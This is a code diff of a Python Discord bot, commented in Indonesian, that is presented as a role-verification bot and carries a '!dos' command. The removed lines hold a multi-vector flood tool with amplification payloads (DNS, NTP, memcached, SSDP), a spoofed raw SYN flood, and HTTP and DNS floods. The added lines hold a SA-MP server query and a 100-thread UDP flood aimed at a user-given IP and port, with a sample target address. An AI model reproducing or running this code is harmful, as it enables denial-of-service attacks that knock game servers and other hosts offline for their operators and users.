@@ -5,6 +5,7 @@ import time
 import codecs
 import random
 import socket
+import struct
 import asyncio
 import threading
 from http.server import BaseHTTPRequestHandler, HTTPServer
@@ -37,291 +38,94 @@ def save_config(data):
 def make_embed(teks, warna):
     return discord.Embed(description=teks, color=warna)
 
-# ============ DDoS PAYLOADS ============
-Pacotes = [
-    codecs.decode("53414d5090d91d4d611e700a465b00", "hex_codec"),
-    codecs.decode("53414d509538e1a9611e63", "hex_codec"),
-    codecs.decode("53414d509538e1a9611e69", "hex_codec"),
-    codecs.decode("53414d509538e1a9611e72", "hex_codec"),
-    codecs.decode("081e62da", "hex_codec"),
-    codecs.decode("081e77da", "hex_codec"),
-    codecs.decode("081e4dda", "hex_codec"),
-    codecs.decode("021efd40", "hex_codec"),
-    codecs.decode("081e7eda", "hex_codec"),
-]
+# ============ SA-MP QUERY ============
+def query_samp_server(ip, port, timeout=3.0):
+    ip_bytes = socket.inet_aton(ip)
+    port_bytes = struct.pack("<H", port)
+    pkt = b"SAMP" + ip_bytes + port_bytes + b"i" + b"\x00" * 20
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sock.settimeout(timeout)
+        sock.sendto(pkt, (ip, port))
+        data, _ = sock.recvfrom(4096)
+        sock.close()
+        if len(data) < 11 or data[:4] != b"SAMP":
+            return {"hostname": "Unknown"}
+        pos = 11
+        password = data[pos]; pos += 1
+        players = data[pos]; pos += 1
+        max_players = data[pos]; pos += 1
 
-AMP_PAYLOADS = {
-    "dns": codecs.decode("0000000000000000000000000000000000000000000000000000000000000000", "hex_codec"),
-    "ntp": codecs.decode("e30004fa00000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000", "hex_codec"),
-    "memcached": codecs.decode("00000000000000010000000000000000", "hex_codec"),
-    "ssdp": codecs.decode("4d2d534541524348202a20485454502f312e310d0a484f53543a203233392e3235352e3235352e3235303a313930300d0a4d414e3a2022737364703a646973636f766572220d0a4d583a20330d0a53543a2075726e3a736368656d61732d75706e702d6f72673a6465766963653a496e7465726e6574476174657761794465766963653a310d0a0d0a", "hex_codec"),
-    "chargen": codecs.decode("7b224445425547223a22454e41424c4544227d", "hex_codec"),
-}
+        def read_str():
+            nonlocal pos
+            if pos + 2 > len(data):
+                return ""
+            length = struct.unpack("<H", data[pos:pos + 2])[0]
+            pos += 2
+            s = data[pos:pos + length].decode("utf-8", errors="replace")
+            pos += length
+            return s
+
+        hostname = read_str()
+        gamemode = read_str()
+        return {
+            "hostname": hostname or "Unknown",
+            "gamemode": gamemode or "Unknown",
+            "players": players,
+            "max_players": max_players,
+            "password": bool(password),
+        }
+    except Exception:
+        return {"hostname": "Unknown"}
+
+
+# ============ PAYLOAD ASLI ddos.py ============
+Pacotes = [codecs.decode("53414d5090d91d4d611e700a465b00","hex_codec"),#p
+                       codecs.decode("53414d509538e1a9611e63","hex_codec"),#c
+                       codecs.decode("53414d509538e1a9611e69","hex_codec"),#i
+                       codecs.decode("53414d509538e1a9611e72","hex_codec"),#r
+                       codecs.decode("081e62da","hex_codec"), #cookie port 7796
+                       codecs.decode("081e77da","hex_codec"),#cookie port 7777
+                       codecs.decode("081e4dda","hex_codec"),#cookie port 7771
+                       codecs.decode("021efd40","hex_codec"),#cookie port 7784
+                       codecs.decode("021efd40","hex_codec"),#cookie port 1111 
+                       codecs.decode("081e7eda","hex_codec")#cookie port 1111 tambem
+                       ]
 
 # ============ STATE ============
 dos_running = False
 dos_abort = False
-dos_stats = {
-    "udp": 0, "udp_err": 0,
-    "tcp": 0, "tcp_err": 0,
-    "amp": 0, "amp_err": 0,
-    "http": 0, "http_err": 0,
-    "raw_syn": 0, "raw_err": 0,
-    "dns_resp": 0, "dns_err": 0,
-}
-dos_start_time = 0
-dos_end_time = 0
 dos_ip = ""
 dos_port = 0
+dos_end_time = 0
 
-def udp_flood():
-    global dos_stats
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            sock.settimeout(0.5)
-            msg = Pacotes[random.randrange(0, 3)]
-            sock.sendto(msg, (dos_ip, dos_port))
-            dos_stats["udp"] += 1
-
-            if dos_port == 7777:
-                sock.sendto(Pacotes[5], (dos_ip, dos_port))
-            elif dos_port == 7796:
-                sock.sendto(Pacotes[4], (dos_ip, dos_port))
-            elif dos_port == 7771:
-                sock.sendto(Pacotes[6], (dos_ip, dos_port))
-            elif dos_port == 7784:
-                sock.sendto(Pacotes[7], (dos_ip, dos_port))
-            elif dos_port == 1111:
-                sock.sendto(Pacotes[8], (dos_ip, dos_port))
-            sock.close()
-        except OSError:
-            dos_stats["udp_err"] += 1
-        except Exception:
-            pass
-
-def tcp_flood(target_port=None):
-    global dos_stats
-    port = target_port or dos_port
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            sock.settimeout(2.0)
-            sock.connect((dos_ip, port))
-            dos_stats["tcp"] += 1
-            sock.send(b"A" * 1024)
-            time.sleep(0.05)
-            sock.close()
-        except OSError:
-            dos_stats["tcp_err"] += 1
-        except Exception:
-            pass
-
-def amp_flood(idx):
-    global dos_stats
-    keys = list(AMP_PAYLOADS.keys())
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            sock.settimeout(0.5)
-            msg = AMP_PAYLOADS[keys[idx % len(keys)]]
-            sock.sendto(msg, (dos_ip, dos_port))
-            dos_stats["amp"] += 1
-            sock.close()
-        except OSError:
-            dos_stats["amp_err"] += 1
-        except Exception:
-            pass
-
-def http_flood():
-    global dos_stats
-    paths = ["/", "/api", "/login", "/.env", "/admin", "/phpmyadmin", "/wp-admin", "/server-status"]
-    user_agents = [
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0",
-        "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15",
-        "curl/8.4.0",
-        "python-requests/2.31.0",
-    ]
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            sock.settimeout(2.0)
-            sock.connect((dos_ip, 80))
-            path = random.choice(paths)
-            ua = random.choice(user_agents)
-            req = (
-                f"GET {path} HTTP/1.1\r\n"
-                f"Host: {dos_ip}\r\n"
-                f"User-Agent: {ua}\r\n"
-                f"Accept: */*\r\n"
-                f"Connection: keep-alive\r\n"
-                f"Cache-Control: no-cache\r\n\r\n"
-            )
-            sock.send(req.encode())
-            dos_stats["http"] += 1
-            sock.recv(4096)
-            sock.close()
-        except OSError:
-            dos_stats["http_err"] += 1
-        except Exception:
-            pass
-
-def raw_syn_flood():
-    global dos_stats
-    try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_TCP)
-        s.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
-    except PermissionError:
-        print("[RAW] Permission denied - butuh root. Skip raw SYN flood.")
-        return
-    except OSError as e:
-        print(f"[RAW] Gagal buka raw socket: {e}")
-        return
-
-    def checksum(data):
-        if len(data) % 2:
-            data += b'\x00'
-        s = 0
-        for i in range(0, len(data), 2):
-            s += (data[i] << 8) + data[i + 1]
-        s = (s >> 16) + (s & 0xffff)
-        s += s >> 16
-        return ~s & 0xffff
-
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            src_ip = f"{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}"
-            src_port = random.randint(1024, 65535)
-            seq = random.randint(1, 0xFFFFFFFF)
-
-            ip_ver_ihl = 0x45
-            ip_tos = 0
-            ip_total_len = 40
-            ip_id = random.randint(0, 65535)
-            ip_flags_offset = 0
-            ip_ttl = 64
-            ip_protocol = 6
-            src_ip_int = int.from_bytes(socket.inet_aton(src_ip), "big")
-            dst_ip_int = int.from_bytes(socket.inet_aton(dos_ip), "big")
-
-            ip_header = (
-                bytes([ip_ver_ihl, ip_tos]) +
-                ip_total_len.to_bytes(2, "big") +
-                ip_id.to_bytes(2, "big") +
-                ip_flags_offset.to_bytes(2, "big") +
-                bytes([ip_ttl, ip_protocol]) +
-                (0).to_bytes(2, "big") +
-                src_ip_int.to_bytes(4, "big") +
-                dst_ip_int.to_bytes(4, "big")
-            )
-            ip_csum = checksum(ip_header)
-            ip_header = ip_header[:10] + ip_csum.to_bytes(2, "big") + ip_header[12:]
-
-            src_port_b = src_port.to_bytes(2, "big")
-            dst_port_b = dos_port.to_bytes(2, "big")
-            seq_b = seq.to_bytes(4, "big")
-            ack_b = (0).to_bytes(4, "big")
-            data_offset = (5 << 4)
-            flags = 0x02
-            window = 65535
-            tcp_header = (
-                src_port_b + dst_port_b + seq_b + ack_b +
-                bytes([data_offset, flags]) +
-                window.to_bytes(2, "big") +
-                (0).to_bytes(2, "big") +
-                (0).to_bytes(2, "big")
-            )
-
-            pseudo = (
-                src_ip_int.to_bytes(4, "big") +
-                dst_ip_int.to_bytes(4, "big") +
-                bytes([0, 6]) +
-                (20).to_bytes(2, "big")
-            )
-            tcp_csum = checksum(pseudo + tcp_header)
-            tcp_header = tcp_header[:16] + tcp_csum.to_bytes(2, "big") + tcp_header[18:]
-
-            packet = ip_header + tcp_header
-            s.sendto(packet, (dos_ip, 0))
-            dos_stats["raw_syn"] += 1
-        except OSError:
-            dos_stats["raw_err"] += 1
-        except Exception:
-            pass
-
-def dns_flood():
-    global dos_stats
-    qname = b"\x06google\x03com\x00"
-    header = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
-    question = qname + b"\x00\x01\x00\x01"
-    dns_packet = header + question
-
-    while dos_running and not dos_abort and time.time() < dos_end_time:
-        try:
-            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            sock.settimeout(0.3)
-            sock.sendto(dns_packet, (dos_ip, 53))
-            dos_stats["dns_resp"] += 1
-            sock.close()
-        except OSError:
-            dos_stats["dns_err"] += 1
-        except Exception:
-            pass
-
-def start_dos(ip, port, duration_minutes, on_progress, on_finish, loop):
-    global dos_running, dos_abort, dos_stats, dos_start_time, dos_end_time, dos_ip, dos_port
-    if dos_running:
-        return None
-    dos_running = True
-    dos_abort = False
-    dos_stats = {
-        "udp": 0, "udp_err": 0, "tcp": 0, "tcp_err": 0, "amp": 0, "amp_err": 0,
-        "http": 0, "http_err": 0, "raw_syn": 0, "raw_err": 0, "dns_resp": 0, "dns_err": 0,
-    }
-    dos_start_time = time.time()
-    dos_end_time = dos_start_time + duration_minutes * 60
-    dos_ip = ip
-    dos_port = port
-
-    for _ in range(100):
-        threading.Thread(target=udp_flood, daemon=True).start()
-    for _ in range(100):
-        threading.Thread(target=tcp_flood, daemon=True).start()
-    for i in range(50):
-        threading.Thread(target=amp_flood, args=(i,), daemon=True).start()
-    for _ in range(50):
-        threading.Thread(target=http_flood, daemon=True).start()
-    for _ in range(10):
-        threading.Thread(target=raw_syn_flood, daemon=True).start()
-    for _ in range(20):
-        threading.Thread(target=dns_flood, daemon=True).start()
-    alt_ports = [80, 443, 22, 23, 53, 8080, 3306, 445, 3389, 5900]
-    for i in range(25):
-        threading.Thread(target=tcp_flood, args=(alt_ports[i % len(alt_ports)],), daemon=True).start()
-
-    async def progress_loop():
+class MyThread(threading.Thread):
+    def run(self):
         while dos_running and not dos_abort and time.time() < dos_end_time:
-            await asyncio.sleep(30)
-            if dos_running and not dos_abort:
-                elapsed = time.time() - dos_start_time
-                remaining = max(0, dos_end_time - time.time())
-                await on_progress(dos_stats, elapsed, remaining)
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                msg = Pacotes[random.randrange(0, 3)]
+                sock.sendto(msg, (dos_ip, dos_port))
 
-    async def finish_loop():
-        while dos_running and not dos_abort and time.time() < dos_end_time:
-            await asyncio.sleep(1)
-        if dos_running and not dos_abort:
-            dos_running = False
-            await on_finish(dos_stats, time.time() - dos_start_time)
+                if dos_port == 7777:
+                    sock.sendto(Pacotes[5], (dos_ip, dos_port))
+                elif dos_port == 7796:
+                    sock.sendto(Pacotes[4], (dos_ip, dos_port))
+                elif dos_port == 7771:
+                    sock.sendto(Pacotes[6], (dos_ip, dos_port))
+                elif dos_port == 7784:
+                    sock.sendto(Pacotes[7], (dos_ip, dos_port))
+                elif dos_port == 1111:
+                    sock.sendto(Pacotes[9], (dos_ip, dos_port))
+                sock.close()
+            except Exception:
+                pass
 
-    asyncio.run_coroutine_threadsafe(progress_loop(), loop)
-    asyncio.run_coroutine_threadsafe(finish_loop(), loop)
-    return True
 
 # ============ BOT ============
 intents = discord.Intents.default()
 intents.guilds = True
-intents.members = True  # FIX: bukan guild_members
+intents.members = True
 intents.guild_messages = True
 intents.message_content = True
 
@@ -333,7 +137,6 @@ async def on_ready():
     print(f"Connected to {len(bot.guilds)} server(s)")
     await bot.change_presence(activity=discord.Activity(type=discord.ActivityType.playing, name="verifikasi Role "))
 
-# ============ VERIFY BUTTON ============
 @bot.event
 async def on_interaction(interaction: discord.Interaction):
     if interaction.type != discord.InteractionType.component:
@@ -380,7 +183,6 @@ async def on_interaction(interaction: discord.Interaction):
     except Exception as e:
         print("Gagal verifikasi:", e)
 
-# ============ !setup @role ============
 @bot.command(name="setup")
 async def setup_cmd(ctx, *, teks: str = ""):
     if not ctx.author.guild_permissions.administrator:
@@ -432,80 +234,70 @@ async def setup_cmd(ctx, *, teks: str = ""):
         print("Tidak bisa hapus pesan (butuh izin Manage Messages)")
     await ctx.send(embed=panel, view=tombol)
 
-# ============ !dos ============
+# ============ !dos [ip] [port] [menit] ============
 @bot.command(name="dos")
-async def dos_cmd(ctx, ip: str = "", port: str = "", waktu: str = ""):
+async def dos_cmd(ctx, ip: str = "", port: str = "", menit: str = ""):
+    global dos_running, dos_abort, dos_ip, dos_port, dos_end_time
+
     if not ctx.author.guild_permissions.administrator:
         return await ctx.reply("❌ Kamu tidak punya izin untuk perintah ini.")
     if dos_running:
         return await ctx.reply("⚠️ DDoS sedang berjalan. Ketik `!dosstop` buat stop.")
 
-    if not ip or not port or not waktu:
-        return await ctx.reply("❌ Cara pakai: `!dos [ip] [port] [waktu_menit]`\nContoh: `!dos 64.235.37.34 7003 60` (60 menit)")
+    if not ip or not port or not menit:
+        return await ctx.reply("❌ Cara pakai: `!dos [ip] [port] [menit]`\nContoh: `!dos 64.235.37.34 7003 60` (60 menit)")
 
     try:
         port_num = int(port)
-        waktu_num = int(waktu)
+        menit_num = int(menit)
     except ValueError:
-        return await ctx.reply("❌ Port dan waktu harus angka.")
+        return await ctx.reply("❌ Port dan menit harus angka.")
 
     if port_num < 1 or port_num > 65535:
         return await ctx.reply("❌ Port harus 1-65535.")
-    if waktu_num < 1 or waktu_num > 600:
-        return await ctx.reply("❌ Waktu harus 1-600 menit (maks 10 jam).")
+    if menit_num < 1 or menit_num > 600:
+        return await ctx.reply("❌ Menit harus 1-600 (maks 10 jam).")
+
+    # Query hostname server (tampil di bot, BUKAN di Railway logs)
+    info = await asyncio.to_thread(query_samp_server, ip, port_num, 3.0)
+    hostname = info.get("hostname", "Unknown")
 
     status_msg = await ctx.reply(
-        f"🚀 **DDoS ULTRA-BRUTAL V2 dimulai!**\n"
-        f"🎯 Target: `{ip}:{port_num}`\n"
-        f"⏱️ Waktu: **{waktu_num} menit**\n"
-        f"⚡ Vektor: UDP (100) + TCP SYN (100) + Amp (50) + HTTP L7 (50) + RAW SYN (10) + DNS (20) + Alt-Port (25)\n"
-        f"📊 Total: **355 threads** parallel\n"
-        f"🔧 Multi-vector: SA-MP packet + TCP SYN + Amp + HTTP L7 + spoofed RAW SYN + DNS query\n"
-        f"⏳ Update progress tiap 30 detik..."
+        f"🚀 **DDoS dimulai!**\n"
+        f"🏷️ **Hostname:** `{hostname}`\n"
+        f"🎯 **Target:** `{ip}:{port_num}`\n"
+        f"⏱️ **Durasi:** {menit_num} menit\n"
+        f"👥 **Threads:** 100 UDP"
     )
 
-    async def on_progress(stats, elapsed, remaining):
-        elapsed_min = elapsed / 60
-        remain_min = remaining / 60
-        total = stats['udp'] + stats['tcp'] + stats['amp'] + stats['http'] + stats['raw_syn'] + stats['dns_resp']
-        try:
-            await status_msg.edit(content=(
-                f"🚀 **DDoS ULTRA-BRUTAL V2 - PROGRESS**\n"
-                f"🎯 Target: `{ip}:{port_num}`\n"
-                f"⏱️ Elapsed: {elapsed_min:.1f}m / Remaining: {remain_min:.1f}m\n"
-                f"📤 UDP: {stats['udp']:,} (err {stats['udp_err']})\n"
-                f"📤 TCP: {stats['tcp']:,} (err {stats['tcp_err']})\n"
-                f"📤 AMP: {stats['amp']:,} (err {stats['amp_err']})\n"
-                f"📤 HTTP: {stats['http']:,} (err {stats['http_err']})\n"
-                f"📤 RAW SYN: {stats['raw_syn']:,} (err {stats['raw_err']})\n"
-                f"📤 DNS: {stats['dns_resp']:,} (err {stats['dns_err']})\n"
-                f"📊 Total: **{total:,}** packets\n"
-                f"⏳ Use `!dosstop` to stop."
-            ))
-        except Exception:
-            pass
+    dos_ip = ip
+    dos_port = port_num
+    dos_running = True
+    dos_abort = False
+    dos_end_time = time.time() + menit_num * 60
 
-    async def on_finish(stats, duration):
-        dur_min = duration / 60
-        total = stats['udp'] + stats['tcp'] + stats['amp'] + stats['http'] + stats['raw_syn'] + stats['dns_resp']
-        try:
-            await status_msg.edit(content=(
-                f"✅ **DDoS SELESAI**\n"
-                f"🎯 Target: `{ip}:{port_num}`\n"
-                f"⏱️ Durasi: {dur_min:.1f} menit\n\n"
-                f"**📊 STATS:**\n"
-                f"UDP: {stats['udp']:,} sent | {stats['udp_err']} err\n"
-                f"TCP: {stats['tcp']:,} sent | {stats['tcp_err']} err\n"
-                f"Amp: {stats['amp']:,} sent | {stats['amp_err']} err\n"
-                f"HTTP: {stats['http']:,} sent | {stats['http_err']} err\n"
-                f"RAW SYN: {stats['raw_syn']:,} sent | {stats['raw_err']} err\n"
-                f"DNS: {stats['dns_resp']:,} sent | {stats['dns_err']} err\n"
-                f"**Total: {total:,} packets**"
-            ))
-        except Exception:
-            pass
+    for x in range(100):
+        t = MyThread()
+        t.daemon = True
+        t.start()
+        time.sleep(0.1)
 
-    start_dos(ip, port_num, waktu_num, on_progress, on_finish, asyncio.get_event_loop())
+    async def watcher():
+        while dos_running and not dos_abort and time.time() < dos_end_time:
+            await asyncio.sleep(1)
+        if dos_running and not dos_abort:
+            globals()["dos_running"] = False
+            try:
+                await status_msg.edit(content=(
+                    f"✅ **DDoS selesai**\n"
+                    f"🏷️ **Hostname:** `{hostname}`\n"
+                    f"🎯 **Target:** `{ip}:{port_num}`\n"
+                    f"⏱️ **Durasi:** {menit_num} menit"
+                ))
+            except Exception:
+                pass
+
+    asyncio.create_task(watcher())
 
 # ============ !dosstop ============
 @bot.command(name="dosstop")
@@ -523,10 +315,7 @@ async def dosstop_cmd(ctx):
 class HealthHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         if self.path == "/" or self.path == "/healthz":
-            total = (dos_stats["udp"] + dos_stats["tcp"] + dos_stats["amp"] +
-                     dos_stats["http"] + dos_stats["raw_syn"] + dos_stats["dns_resp"])
-            status = "RUNNING" if dos_running else "idle"
-            body = f"OK | DDoS: {status} | sent: {total}"
+            body = "OK"
             self.send_response(200)
             self.end_headers()
             self.wfile.write(body.encode())
